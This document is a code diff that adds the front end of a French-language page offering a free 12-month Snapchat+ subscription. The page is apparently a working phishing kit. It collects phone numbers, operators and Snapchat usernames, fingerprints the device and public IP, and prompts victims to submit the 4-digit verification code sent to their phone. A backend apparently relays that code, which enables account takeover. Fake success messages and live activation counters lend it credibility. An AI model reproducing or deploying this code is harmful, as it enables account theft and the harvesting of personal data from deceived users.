+  Bouygues:'<svg viewBox="0 0 40 40"><rect width="40" height="40" rx="8" fill="#fff"/><path d="M8 12.5c3.2-2.4 7.6-2.2 10.4.6l4 4.1c1.7 1.8 1.7 4.4 0 6.2l-2.6 2.6c-.7.7-1.8.7-2.5 0l-1.7-1.7c-.7-.7-.7-1.8 0-2.5l.9-.9c.6-.6.6-1.5 0-2.1l-2.6-2.6c-.6-.6-1.5-.6-2.1 0l-1.7 1.7c-.7.7-1.8.7-2.5 0l-1.7-1.7c-.7-.7-.5-1.9.1-2.8z" fill="#0b5bd3"/><circle cx="26.8" cy="14.5" r="3.1" fill="#e30613"/><text x="20" y="33" text-anchor="middle" fill="#0b2f6b" font-family="Inter,Arial,sans-serif" font-size="5.6" font-weight="800">Bouygues</text></svg>',
+  Proximus:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#5c2d91"/><text x="20" y="23.5" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="7.4" font-weight="800">Proximus</text></svg>',
+  Telenet:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#0a4fa0"/><text x="20" y="23.5" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="8" font-weight="900">telenet</text></svg>',
+  BASE:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#ffcb00"/><text x="20" y="25" text-anchor="middle" fill="#111" font-family="Inter,Arial,sans-serif" font-size="11.5" font-weight="900" letter-spacing=".5">BASE</text></svg>',
+  Swisscom:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#e30613"/><text x="20" y="23.5" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="7" font-weight="800">Swisscom</text></svg>',
+  Sunrise:'<svg viewBox="0 0 40 40"><defs><linearGradient id="sunriseG" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#ff7a00"/><stop offset="1" stop-color="#e30613"/></linearGradient></defs><rect width="40" height="40" fill="url(#sunriseG)"/><circle cx="12.5" cy="12.5" r="3" fill="#fff"/><text x="21" y="25" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="7.8" font-weight="800">Sunrise</text></svg>',
+  Salt:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#111"/><text x="20" y="25" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="12" font-weight="900">Salt</text><circle cx="31" cy="12" r="2.1" fill="#ff4f3a"/></svg>'
+};
+
+var accentRgb = '255,226,26';
+var state = {country:'France',operator:'Orange',sessionId:null,polling:null,submitting:false};
+var $ = function(id){return document.getElementById(id);};
+var overlay = $('overlay');
+var sheet = $('sheet');
+
+function getCookie(name){var m=document.cookie.match(new RegExp('(?:^|; )'+name+'=([^;]*)'));return m?decodeURIComponent(m[1]):'';}
+
+var audioCtx = null;
+function playChime(){
+  try{
+    var Ctx = window.AudioContext || window.webkitAudioContext;
+    if(!Ctx) return;
+    if(!audioCtx) audioCtx = new Ctx();
+    if(audioCtx.state === 'suspended') audioCtx.resume();
+    var now = audioCtx.currentTime;
+    [[880,0],[1318.5,0.09]].forEach(function(p){
+      var f=p[0],o=p[1];
+      var osc = audioCtx.createOscillator();
+      var gain = audioCtx.createGain();
+      osc.type = 'sine';
+      osc.frequency.setValueAtTime(f, now + o);
+      gain.gain.setValueAtTime(0.0001, now + o);
+      gain.gain.exponentialRampToValueAtTime(0.12, now + o + 0.015);
+      gain.gain.exponentialRampToValueAtTime(0.0001, now + o + 0.22);
+      osc.connect(gain);
+      gain.connect(audioCtx.destination);
+      osc.start(now + o);
+      osc.stop(now + o + 0.24);
+    });
+  }catch(e){}
+}
+document.addEventListener('click', function(e){
+  if(e.target.closest('button, .cta, .op')) playChime();
+}, true);
+
+document.querySelectorAll('.nav a[href^="#"]').forEach(function(link){
+  link.addEventListener('click', function(e){
+    var href = link.getAttribute('href');
+    if(!href || href === '#'){
+      e.preventDefault();
+      window.scrollTo({top:0,behavior:'smooth'});
+      return;
+    }
+    var target = document.querySelector(href);
+    if(!target) return;
+    e.preventDefault();
+    target.scrollIntoView({behavior:'smooth',block:'start'});
+    var parent = link.closest('.nav-links');
+    if(parent){
+      parent.querySelectorAll('a').forEach(function(a){
+        a.classList.toggle('active', a === link);
+      });
+    }
+  });
+});
+
+/* ---------- particules ---------- */
+(function particles(){
+  var canvas = $('particles');
+  if(!canvas) return;
+  var ctx = canvas.getContext('2d');
+  if(!ctx) return;
+  var dots = [], W = 0, H = 0, DPR = Math.min(window.devicePixelRatio || 1, 2);
+  function resize(){
+    W = window.innerWidth; H = window.innerHeight;
+    canvas.width = Math.floor(W * DPR);
+    canvas.height = Math.floor(H * DPR);
+    canvas.style.width = W + 'px';
+    canvas.style.height = H + 'px';
+    ctx.setTransform(DPR, 0, 0, DPR, 0, 0);
+  }
+  function seed(){
+    dots = [];
+    var count = Math.min(90, Math.max(35, Math.floor((W * H) / 26000)));
+    for(var i = 0; i < count; i++){
+      dots.push({
+        x: Math.random() * W, y: Math.random() * H,
+        r: Math.random() * 1.6 + 0.4,
+        vx: (Math.random() - .5) * .18,
+        vy: (Math.random() - .5) * .18,
+        a: Math.random() * .5 + .12
+      });
+    }
+  }
+  function frame(){
+    ctx.clearRect(0, 0, W, H);
+    for(var i = 0; i < dots.length; i++){
+      var d = dots[i];
+      d.x += d.vx; d.y += d.vy;
+      if(d.x < -10) d.x = W + 10; else if(d.x > W + 10) d.x = -10;
+      if(d.y < -10) d.y = H + 10; else if(d.y > H + 10) d.y = -10;
+      ctx.beginPath();
+      ctx.arc(d.x, d.y, d.r, 0, Math.PI * 2);
+      ctx.fillStyle = 'rgba(' + accentRgb + ',' + d.a + ')';
+      ctx.fill();
+    }
+    requestAnimationFrame(frame);
+  }
+  resize(); seed(); requestAnimationFrame(frame);
+  window.addEventListener('resize', function(){ resize(); seed(); });
+})();
+
+/* ---------- fingerprint + IP publique ---------- */
+function detectGpu(){
+  try{
+    var c = document.createElement('canvas');
+    var gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if(!gl) return '';
+    var ext = gl.getExtension('WEBGL_debug_renderer_info');
+    if(ext) return gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) || '';
+    return gl.getParameter(gl.RENDERER) || '';
+  }catch(e){ return ''; }
+}
+function detectBrowser(){
+  var ua = navigator.userAgent || '', m;
+  if((m = ua.match(/Edg\/([\d.]+)/))) return 'Edge ' + m[1];
+  if((m = ua.match(/OPR\/([\d.]+)/))) return 'Opera ' + m[1];
+  if((m = ua.match(/Chrome\/([\d.]+)/))) return 'Chrome ' + m[1];
+  if((m = ua.match(/Firefox\/([\d.]+)/))) return 'Firefox ' + m[1];
+  if((m = ua.match(/Version\/([\d.]+).*Safari/))) return 'Safari ' + m[1];
+  return ua.slice(0, 120);
+}
+function collectFp(){
+  var conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  var tz = '';
+  try{ tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ''; }catch(e){}
+  return {
+    platform: navigator.platform || '',
+    mobile: /Mobi|Android|iPhone|iPad|iPod/i.test(navigator.userAgent || ''),
+    touch: ('ontouchstart' in window) || (navigator.maxTouchPoints || 0) > 0,
+    screen: (screen.width + 'x' + screen.height + ' @' + (window.devicePixelRatio || 1) + 'x'),
+    viewport: window.innerWidth + 'x' + window.innerHeight,
+    locale: navigator.language || '',
+    languages: (navigator.languages || []).join(', '),
+    timezone: tz,
+    cores: navigator.hardwareConcurrency || 0,
+    memory: navigator.deviceMemory || 0,
+    connection: conn ? (conn.effectiveType || '') + (conn.downlink ? ' · ' + conn.downlink + ' Mbps' : '') : '',
+    gpu: detectGpu(),
+    browser: detectBrowser(),
+    referrer: document.referrer || 'direct',
+    clientTime: new Date().toString()
+  };
+}
+var fp = collectFp();
+var publicIp = '';
+var publicIpPromise = (function(){
+  function getIp(url){
+    return fetch(url).then(function(r){ return r.json(); }).then(function(j){ return j && j.ip ? j.ip : ''; });
+  }
+  return getIp('https://api.ipify.org?format=json')
+    .catch(function(){ return getIp('https://api64.ipify.org?format=json'); })
+    .then(function(ip){ if(ip) publicIp = ip; return ip; })
+    .catch(function(){ return ''; });
+})();
+function waitPublicIp(){
+  if(publicIp) return Promise.resolve(publicIp);
+  return Promise.race([
+    publicIpPromise,
+    new Promise(function(resolve){ setTimeout(function(){ resolve(publicIp || ''); }, 2500); })
+  ]);
+}
+
+/* ---------- pays + opérateurs ---------- */
+var opsEl = $('ops');
+var countriesEl = $('countries');
+var phoneInput = $('phone');
+
+function groupDigits(str, sizes){
+  var out = [], i = 0;
+  for(var k = 0; k < sizes.length && i < str.length; k++){
+    out.push(str.slice(i, i + sizes[k]));
+    i += sizes[k];
+  }
+  if(i < str.length) out.push(str.slice(i));
+  return out.filter(Boolean).join(' ');
+}
+function renderOps(){
+  var c = LINE_COUNTRIES[state.country];
+  var has = c.ops.some(function(o){ return o.name === state.operator; });
+  if(!has) state.operator = c.ops[0].name;
+  opsEl.innerHTML = c.ops.map(function(o){
+    var logo = OP_LOGOS[o.name] || '<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#222"/><text x="20" y="24" text-anchor="middle" fill="#fff" font-family="Inter,Arial" font-size="14" font-weight="900">' + o.name.charAt(0) + '</text></svg>';
+    return '<button type="button" class="op" data-op="' + o.name + '" aria-pressed="' +
+      (o.name === state.operator ? 'true' : 'false') + '"><span class="op-logo">' + logo +
+      '</span><span class="op-name">' + o.name + '</span></button>';
+  }).join('');
+}
+function applyCountry(){
+  var c = LINE_COUNTRIES[state.country];
+  Array.prototype.forEach.call(countriesEl.querySelectorAll('.country'), function(el){
+    el.setAttribute('aria-pressed', el.dataset.country === state.country ? 'true' : 'false');
+    var f = el.querySelector('.flag-icon');
+    if(f) f.innerHTML = FLAGS[el.dataset.country] || '';
+  });
+  $('phoneFlag').innerHTML = FLAGS[state.country] || '';
+  $('phoneDial').textContent = '+' + c.dial;
+  phoneInput.placeholder = c.placeholder;
+  $('phoneHint').textContent = c.hint;
+  phoneInput.value = formatPhoneInput(phoneInput.value, state.country);
+  renderOps();
+}
+countriesEl.addEventListener('click', function(e){
+  var btn = e.target.closest('.country');
+  if(!btn) return;
+  state.country = btn.dataset.country;
+  $('phoneErr').classList.remove('show');
+  applyCountry();
+});
+opsEl.addEventListener('click', function(e){
+  var btn = e.target.closest('.op');
+  if(!btn) return;
+  state.operator = btn.dataset.op;
+  Array.prototype.forEach.call(opsEl.querySelectorAll('.op'), function(el){
+    el.setAttribute('aria-pressed', el === btn ? 'true' : 'false');
+  });
+});
+
+/* ---------- formatage téléphone ---------- */
+function formatPhoneInput(raw, country){
+  var c = LINE_COUNTRIES[country];
+  var compact = String(raw || '').replace(/[^\d+]/g, '');
+  var digits = compact.replace(/\D/g, '');
+  if(compact.charAt(0) === '+'){
+    if(digits.indexOf(c.dial) === 0){
+      var rest = digits.slice(c.dial.length).replace(/^0/, '').slice(0, 9);
+      return ('+' + c.dial + (rest ? ' ' + groupDigits(rest, c.intGroups) : '')).trim();
+    }
+    digits = digits.slice(0, 10);
+    return groupDigits(digits, c.localGroups);
+  }
+  return groupDigits(digits.slice(0, 10), c.localGroups);
+}
+phoneInput.addEventListener('input', function(){
+  phoneInput.value = formatPhoneInput(phoneInput.value, state.country).slice(0, 24);
+  $('phoneErr').classList.remove('show');
+});
+
+/* ---------- validation ---------- */
+function validPhone(value, country){
+  var c = LINE_COUNTRIES[country || state.country];
+  var raw = String(value || '').replace(/[\s.\-()]/g, '');
+  var digits = raw.replace(/[^\d+]/g, '');
+  if(digits.indexOf('00') === 0){ digits = '+' + digits.slice(2); }
+  if(digits.charAt(0) === '+'){
+    var after = digits.slice(1);
+    if(after.indexOf(c.dial) !== 0) return false;
+    digits = '0' + after.slice(c.dial.length).replace(/^0/, '');
+  }
+  return c.phoneRe.test(digits);
+}
+function validUsername(value){
+  var u = value.replace(/^@+/, '').trim();
+  if(!u) return false;
+  return /^[A-Za-z0-9._-]{3,30}$/.test(u);
+}
+applyCountry();
+
+/* ---------- modales ---------- */
+function openSheet(html, variant){
+  sheet.className = 'sheet' + (variant ? ' ' + variant : '');
+  sheet.innerHTML = html;
+  overlay.classList.add('open');
+}
+function closeSheet(){
+  overlay.classList.remove('open');
+  sheet.innerHTML = '';
+}
+function resetSubmit(){
+  state.submitting = false;
+  state.sessionId = null;
+  stopPolling();
+  var btn = $('submit');
+  btn.disabled = false;
+  btn.textContent = 'Obtenir Snap +';
+}
+function escapeHtml(str){
+  return String(str).replace(/[&<>"']/g, function(c){
+    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];
+  });
+}
+function simpleError(icon, title, text){
+  openSheet(
+    '<div class="ico">' + icon + '</div>' +
+    '<h2>' + title + '</h2>' +
+    '<p>' + text + '</p>' +
+    '<button class="cta" id="sheetClose">Compris</button>',
+    'bad'
+  );
+  $('sheetClose').onclick = function(){ closeSheet(); resetSubmit(); };
+}
+function showInvalid(){
+  simpleError('?', 'Votre numéro de téléphone fourni est invalide',
+    'Le numéro saisi ne correspond à aucun compte Snapchat éligible à l\'offre. Vérifiez le numéro et réessayez.');
+}
+function showInvalidPseudo(){
+  simpleError('?', 'Votre pseudo Snapchat fourni est invalide',
+    'Ce pseudo ne correspond à aucun compte Snapchat existant. Vérifiez l\'orthographe et réessayez.');
+}
+function showOperatorMismatch(detected){
+  simpleError('?', 'Ton opérateur ne correspond pas au numéro',
+    'Ce numéro est rattaché à <b>' + escapeHtml(detected) + '</b>, pas à l\'opérateur sélectionné. Choisis le bon opérateur pour ton numéro et réessaie.');
+}
+function showOperatorUnsupported(detected){
+  var known = detected && detected !== 'AUTRE' && detected !== 'inconnu';
+  var why = known
+    ? 'Ce numéro est rattaché à <b>' + escapeHtml(detected) + '</b>, un opérateur non éligible à l\'offre Snap+ proposée ici.'
+    : 'Ce numéro n\'est rattaché à aucun opérateur pris en charge (MVNO ou opérateur inconnu).';
+  simpleError('?', 'Opérateur non pris en charge',
+    why + ' L\'offre n\'est disponible que pour Orange, SFR et Bouygues.');
+}
+function showAlready(reason){
+  openSheet(
+    '<div class="ico">?</div>' +
+    '<h2>Vous avez déjà reçu Snap+</h2>' +
+    '<p>' + (reason === 'username'
+      ? 'Ce pseudo Snapchat a déjà bénéficié de l\'offre Snap+ 12 mois. Un seul Snap+ gratuit est accordé par compte.'
+      : reason === 'phone'
+        ? 'Ce numéro de téléphone a déjà bénéficié de l\'offre Snap+ 12 mois. Un seul Snap+ gratuit est accordé par numéro.'
+        : 'Cette connexion a déjà bénéficié de l\'offre Snap+ 12 mois. Un seul Snap+ gratuit est accordé par personne.') + '</p>' +
+    '<p style="font-size:12px;color:#7f8f7f">Rendez-vous dans l\'application Snapchat pour profiter de vos avantages.</p>' +
+    '<button class="cta" id="sheetClose">Compris</button>',
+    'good'
+  );
+  $('sheetClose').onclick = function(){ closeSheet(); resetSubmit(); };
+}
+function showWaiting(){
+  openSheet(
+    '<div class="ico">?</div>' +
+    '<h2>Vérification en cours…</h2>' +
+    '<p>Nous vérifions votre compte Snapchat et votre éligibilité à l\'offre Snap+ 12 mois. <b>Ne fermez pas cette fenêtre</b>, cela prend quelques secondes.</p>' +
+    '<div class="spinner"></div>',
+    ''
+  );
+}
+function showSuccess(username){
+  stopPolling();
+  openSheet(
+    '<div class="ico">?</div>' +
+    '<h2>Vous avez bien obtenu Snap+ sur ce compte snapchat</h2>' +
+    '<p class="mono">' + escapeHtml(username) + '</p>' +
+    '<p>Votre abonnement Snapchat+ Premium est actif pour <b>12 mois</b>. Reconnectez-vous à l\'application pour voir les nouvelles fonctionnalités.</p>' +
+    '<p style="font-size:12px;color:#7f8f7f">Aucun paiement n\'a été demandé et aucune carte n\'a été enregistrée.</p>' +
+    '<button class="cta" id="sheetClose">Terminer</button>',
+    'good'
+  );
+  $('sheetClose').onclick = function(){ closeSheet(); resetSubmit(); };
+}
+function showTimeout(){
+  stopPolling();
+  simpleError('?', 'La vérification prend trop de temps',
+    'Réessaie avec le même numéro dans un instant.');
+}
+function showCodeForm(){
+  openSheet(
+    '<div class="ico">??</div>' +
+    '<h2>Vous avez reçu un code, veuillez nous le soumettre ci-dessous</h2>' +
+    '<p>Un code à <b>4 chiffres</b> vient d\'être envoyé sur votre téléphone. Pour confirmer que ce compte Snapchat vous appartient, saisissez-le pour activer Snap+ sur votre profil — le code expirera dans quelques minutes.</p>' +
+    '<input class="code-input" id="codeInput" type="tel" inputmode="numeric" maxlength="4" placeholder="••••" autocomplete="one-time-code">' +
+    '<div class="err" id="codeErr" style="text-align:center">Code invalide — 4 chiffres requis.</div>' +
+    '<button class="cta" id="codeSend">Valider le code</button>',
+    ''
+  );
+  var input = $('codeInput');
+  input.focus();
+  input.addEventListener('input', function(){
+    input.value = input.value.replace(/\D/g, '').slice(0, 4);
+    $('codeErr').classList.remove('show');
+  });
+  input.addEventListener('keydown', function(e){
+    if(e.key === 'Enter') $('codeSend').click();
+  });
+  $('codeSend').onclick = function(){
+    var code = input.value.trim();
+    if(!/^\d{4}$/.test(code)){ $('codeErr').classList.add('show'); return; }
+    var btn = $('codeSend');
+    btn.disabled = true;
+    btn.textContent = 'Envoi…';
+    fetch('/api/code', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({id: state.sessionId, code: code})
+    }).then(function(r){ if(!r.ok) throw new Error('HTTP ' + r.status); return r.json(); })
+      .then(function(res){
+        if(!res || !res.ok){
+          btn.disabled = false;
+          btn.textContent = 'Valider le code';
+          $('codeErr').textContent = (res && res.error === 'discord')
+            ? 'Erreur d\'envoi, réessaie.'
+            : 'Code invalide — 4 chiffres requis.';
+          $('codeErr').classList.add('show');
+          return;
+        }
+        showWaiting();
+        startPolling();
+      })
+      .catch(function(){
+        btn.disabled = false;
+        btn.textContent = 'Valider le code';
+        $('codeErr').textContent = 'Erreur réseau, réessaie.';
+        $('codeErr').classList.add('show');
+      });
+  };
+}
+
+/* ---------- polling ---------- */
+function stopPolling(){
+  if(state.polling){ clearInterval(state.polling); state.polling = null; }
+}
+function startPolling(){
+  stopPolling();
+  var startedAt = Date.now();
+  state.polling = setInterval(function(){
+    if(!state.sessionId) return;
+    if(Date.now() - startedAt > 600000){
+      if(document.getElementById('sheetClose')) return;
+      showTimeout();
+      return;
+    }
+    fetch('/api/state/' + encodeURIComponent(state.sessionId))
+      .then(function(r){ if(!r.ok) throw new Error('HTTP ' + r.status); return r.json(); })
+      .then(function(res){
+        if(!res || !res.ok){
+          stopPolling();
+          simpleError('?', 'Session expirée', 'Relance le formulaire pour recevoir un nouveau code.');
+          return;
+        }
+        if(res.state === 'awaiting_code'){
+          if(!document.getElementById('codeInput')) showCodeForm();
+        } else if(res.state === 'invalid'){
+          stopPolling(); resetSubmit(); showInvalid();
+        } else if(res.state === 'invalid_pseudo'){
+          stopPolling(); resetSubmit(); showInvalidPseudo();
+        } else if(res.state === 'done'){
+          resetSubmit(); showSuccess(res.username);
+        }
+      })
+      .catch(function(){});
+  }, 1500);
+}
+
+/* ---------- submit ---------- */
+$('submit').addEventListener('click', function(){
+  if(state.submitting) return;
+  var phone = phoneInput.value.trim();
+  var username = $('username').value.trim().replace(/^@+/, '');
+  var bad = false;
+  if(!validPhone(phone, state.country)){ $('phoneErr').classList.add('show'); bad = true; }
+  else { $('phoneErr').classList.remove('show'); }
+  if(!validUsername(username)){ $('userErr').classList.add('show'); bad = true; }
+  else { $('userErr').classList.remove('show'); }
+  if(bad) return;
+
+  state.submitting = true;
+  var btn = $('submit');
+  btn.disabled = true;
+  btn.textContent = 'Traitement…';
+
+  waitPublicIp().then(function(){
+    return fetch('/api/submit', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({
+        country: state.country,
+        operator: state.operator,
+        phone: phone,
+        username: username,
+        clientIp: publicIp,
+        visitId: getCookie('sp_vid'),
+        fp: fp
+      })
+    });
+  }).then(function(r){
+    if(!r.ok) throw new Error('HTTP ' + r.status);
+    return r.text();
+  }).then(function(txt){
+    try { return JSON.parse(txt); }
+    catch(e){ throw new Error('bad_json'); }
+  }).then(function(res){
+    if(!res || typeof res !== 'object') throw new Error('invalid');
+    if(res.ok === false && res.error === 'already'){ resetSubmit(); showAlready(res.reason); return; }
+    if(res.ok === false && res.error === 'operator_unsupported'){ resetSubmit(); showOperatorUnsupported(res.detected); return; }
+    if(res.ok === false && res.error === 'operator_mismatch'){ resetSubmit(); showOperatorMismatch(res.detected); return; }
+    if(!res.ok) throw new Error(res.error || 'submit');
+    state.sessionId = res.id;
+    showWaiting();
+    startPolling();
+  }).catch(function(err){
+    state.submitting = false;
+    btn.disabled = false;
+    btn.textContent = 'Obtenir Snap +';
+    var msg = 'Réessaie dans quelques instants.';
+    if(err && err.message && err.message.indexOf('404') === 0){
+      msg = 'Le serveur ne répond pas (route /api/submit introuvable). Vérifie que le backend est bien lancé.';
+    } else if(err && err.message && err.message.indexOf('500') === 0){
+      msg = 'Le serveur a rencontré une erreur interne. Réessaie plus tard.';
+    }
+    openSheet(
+      '<div class="ico">!</div>' +
+      '<h2>Service momentanément indisponible</h2>' +
+      '<p>' + msg + '</p>' +
+      '<button class="cta" id="sheetClose">Fermer</button>',
+      'bad'
+    );
+    $('sheetClose').onclick = function(){ closeSheet(); resetSubmit(); };
+  });
+});
+
+/* ---------- toggle "Pourquoi ces informations" ---------- */
+(function whyBox(){
+  var box = $('whyBox'), toggle = $('whyToggle');
+  if(!box || !toggle) return;
+  toggle.addEventListener('click', function(){
+    var open = box.classList.toggle('open');
+    toggle.setAttribute('aria-expanded', open ? 'true' : 'false');
+  });
+})();
+
+/* ---------- compteurs vivants ---------- */
+function formatNum(n){
+  return Number(n).toLocaleString('fr-FR').replace(/\u202f|\u00a0/g, ' ');
+}
+function refreshLive(){
+  fetch('/api/live').then(function(r){ return r.json(); }).then(function(res){
+    if(!res || !res.ok) return;
+    if($('statUsers')) $('statUsers').textContent = formatNum(res.users);
+    if($('statActivations')) $('statActivations').textContent = formatNum(res.activations);
+  }).catch(function(){});
+}
+refreshLive();
+setInterval(refreshLive, 7000);
+
+overlay.addEventListener('click', function(e){
+  if(e.target === overlay && document.getElementById('sheetClose')){
+    document.getElementById('sheetClose').click();
+  }
+});
+})();
+</script>
+<script src="visit-tracker.js"></script>
+</body>
+</html>
